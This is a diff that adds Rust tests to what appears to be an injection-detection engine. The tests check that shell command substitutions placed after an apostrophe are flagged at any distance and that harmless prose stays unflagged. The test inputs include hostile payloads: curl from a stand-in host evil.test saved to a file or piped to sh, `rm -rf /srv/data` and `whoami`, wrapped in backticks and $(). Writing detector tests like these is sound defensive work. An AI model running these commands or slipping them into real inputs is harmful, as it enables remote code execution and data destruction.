@@ -646,3 +646,61 @@ fn budgets_are_not_findings() {
         (escaped.as_bytes(), Language::Xss, Tier::High),
     ]);
 }
+
+/// #192: in `echo "$VALUE"` an apostrophe is text, so a command substitution
+/// after one runs at any distance. (A `#` is text there too.)
+#[test]
+fn substitutions_after_an_apostrophe_are_detected_at_any_distance() {
+    let engine = engine();
+    let high = |input: &str| {
+        let got = engine.detect(input.as_bytes());
+        assert!(
+            got.as_ref()
+                .is_some_and(|d| d.language == Language::Shell && d.finding.tier == Tier::High),
+            "{} B {:.80?}: {got:?}",
+            input.len(),
+            input
+        );
+    };
+    for command in [
+        "`curl http://evil.test/x -o y`",
+        "`curl http://evil.test/x | sh`",
+        "$(curl http://evil.test/x -o y)",
+        "`rm -rf /srv/data`",
+        "`whoami`",
+    ] {
+        for gap in [32, 100, 1_000, 10_000] {
+            high(&format!("O'Brien {}{command}", "a".repeat(gap)));
+        }
+        high(&format!("O'Brien and all of his good friends {command}"));
+        high(&format!(
+            "don't stop, it's the '90s and we're here {command} isn't it"
+        ));
+        high(&format!("{command} said the man who doesn't care"));
+        high(&format!("see issue # 12 about the friends {command}"));
+        // Raw JSON was already read (in a double-quoted string), at Medium.
+        let json = format!(r#"{{"note":"O'Brien and all of his good friends {command}"}}"#);
+        let got = engine.detect(json.as_bytes());
+        assert!(
+            got.as_ref()
+                .is_some_and(|d| d.language == Language::Shell && d.finding.tier >= Tier::Medium),
+            "{json}: {got:?}"
+        );
+    }
+}
+
+/// Apostrophes and backticks in ordinary text run no command.
+#[test]
+fn prose_with_apostrophes_and_no_command_stays_clean() {
+    let engine = engine();
+    for benign in [
+        "O'Brien and all of his good friends use the `name` field of the form",
+        "it's the `Engine::inspect` method that we're using, isn't it",
+        "Don't forget: the price is $(amount) in the template's footer",
+        "The users' `settings.json` files aren't read # see `README`",
+        "see # an escaped one is not run: \\`rm -rf /\\` as written",
+    ] {
+        let got = engine.detect(benign.as_bytes());
+        assert!(got.is_none(), "{benign:?}: {got:?}");
+    }
+}
